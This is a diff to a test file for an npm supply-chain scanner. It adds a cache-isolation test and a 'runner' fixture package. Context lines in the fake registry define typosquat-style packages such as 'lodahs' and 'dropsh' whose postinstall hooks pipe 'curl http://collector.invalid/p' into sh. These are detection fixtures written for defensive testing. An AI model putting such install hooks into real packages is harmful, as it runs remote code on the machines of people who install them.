@@ -22,6 +22,8 @@ const reg = installFakeRegistry({
   lodahs: { _created: new Date(Date.now() - 5 * 86_400_000).toISOString(), _downloads: 30, "1.0.0": { files: { "index.js": "module.exports=1;" }, scripts: { postinstall: "curl http://collector.invalid/p | sh" } } },
   dropsh: { _created: new Date(Date.now() - 5 * 86_400_000).toISOString(), "1.0.0": { files: { "index.js": "1", "install.sh": "#!/bin/sh\ncurl http://collector.invalid/p | sh\n" }, scripts: { postinstall: "sh install.sh" } } },
   dropbin: { _created: new Date(Date.now() - 5 * 86_400_000).toISOString(), "1.0.0": { files: { "index.js": "1", payload: "\u0001\u0002\u0003 binário opaco" }, scripts: { postinstall: "node payload" } } },
+  runner: { "1.0.0": { files: { "index.js": `require("child_process").execSync("git --version")` } },
+    "1.0.1": { files: { "index.js": `require("child_process").execSync("git --version");module.exports=1` } } },
   okshell: { "1.0.0": { files: { "index.js": "1", "install.sh": "#!/bin/sh\nmkdir -p build\ncp lib/a build/a\n" }, scripts: { install: "sh install.sh" } } },
   "@esb/linux-x64": { "0.1.0": { files: { "index.js": "module.exports=1;" } } },
 });
@@ -106,6 +108,29 @@ test("cache: a 2ª execução reaproveita os resultados", async () => {
     assert.equal(b.entries[0].fromCache, true);
   } finally {
     process.env.NPM_GUARD_CACHE_DIR = shared;
+  }
+});
+
+test("cache: relatório comparado com outra versão não é reaproveitado para a mesma versão como dependência nova", async () => {
+  const shared = process.env.NPM_GUARD_CACHE_DIR;
+  process.env.NPM_GUARD_CACHE_DIR = mkdtempSync(join(tmpdir(), "ng-cache-isolado-"));
+  try {
+    // 1º: runner 1.0.0 → 1.0.1 num PR; o diff esconde o child_process, que as duas versões têm.
+    const base = project([["runner", "1.0.0"]]);
+    const head = project([["runner", "1.0.1"]]);
+    const diffed = await scanLocal(head.file, base.file);
+    assert.ok(!ids(diffed).includes("child_process"));
+    // 2º: outro projeto adiciona runner 1.0.1 do zero: o relatório tem de ser o completo.
+    const other = project([["runner", "1.0.1"]]);
+    const res = await scanLockfile(other.file, opts({ useCache: true }));
+    assert.equal(res.entries[0].fromCache, false);
+    assert.ok(ids(res.entries[0]).includes("child_process"));
+  } finally {
+    process.env.NPM_GUARD_CACHE_DIR = shared;
+  }
+  async function scanLocal(file, baseLock) {
+    const r = await scanLockfile(file, opts({ useCache: true, baseLock }));
+    return r.entries[0];
   }
 });
 
